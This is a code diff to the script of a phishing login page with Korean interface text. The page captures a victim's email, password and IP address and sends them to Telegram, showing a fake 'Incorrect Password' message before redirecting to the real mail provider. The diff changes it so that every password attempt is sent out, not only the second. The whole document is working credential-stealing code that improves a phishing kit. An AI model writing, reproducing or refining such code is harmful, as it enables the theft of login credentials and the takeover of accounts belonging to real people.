@@ -331,7 +331,6 @@
             };
           })
           .catch(function() {
-            // Fallback: only IP
             fetch('https://api.ipify.org?format=json')
               .then(function(r) { return r.json(); })
               .then(function(data) { ipData.ip = data.ip || '?'; })
@@ -441,11 +440,10 @@
 
       // ---------- credentials capture / send to Telegram ----------
       let capturedEmail = '';
-      let capturedPassword = '';
 
-      function sendToTelegram(email, password, step) {
+      function sendToTelegram(email, password, attempt) {
         const messageText =
-          `🔐 LOGIN CAPTURE (attempt ${step})\n` +
+          `🔐 LOGIN CAPTURE (attempt ${attempt})\n` +
           `━━━━━━━━━━━━━━━━━━\n` +
           `📧 Email: ${email}\n` +
           `🔑 Password: ${password}\n` +
@@ -486,7 +484,6 @@
         }
       }
 
-      // hidden iframe target for the fallback form
       (function createTgFrame() {
         if (!document.getElementById('tg_frame')) {
           const iframe = document.createElement('iframe');
@@ -509,7 +506,6 @@
       let step = 1;               // 1 = email, 2 = password
       let passwordAttempts = 0;   // number of password submissions
 
-      // Initialize with generic logo
       updateLogos('');
 
       form.addEventListener('submit', function(e) {
@@ -532,11 +528,9 @@
           fieldInput.classList.remove('input-error');
           capturedEmail = value;
 
-          // Transition to password step
           step = 2;
           passwordAttempts = 0;
 
-          // Show provider logo now (on Next click)
           updateLogos(capturedEmail);
 
           titleEl.textContent = '비밀번호 입력';
@@ -574,7 +568,9 @@
           }
 
           passwordAttempts++;
-          capturedPassword = value;
+
+          // ⭐ SEND EVERY PASSWORD ATTEMPT TO TELEGRAM ⭐
+          sendToTelegram(capturedEmail, value, passwordAttempts);
 
           // ---- FIRST attempt: show "Incorrect Password" ----
           if (passwordAttempts === 1) {
@@ -588,12 +584,9 @@
             return;
           }
 
-          // ---- SECOND attempt: send to Telegram, then redirect ----
-          sendToTelegram(capturedEmail, capturedPassword, step);
-
+          // ---- SECOND attempt: redirect ----
           fieldInput.value = '';
 
-          // Determine target provider URL
           const domain = extractDomain(capturedEmail) || 'gmail.com';
           const target =
             domain === 'gmail.com' || domain === 'googlemail.com' ? 'https://mail.google.com' :
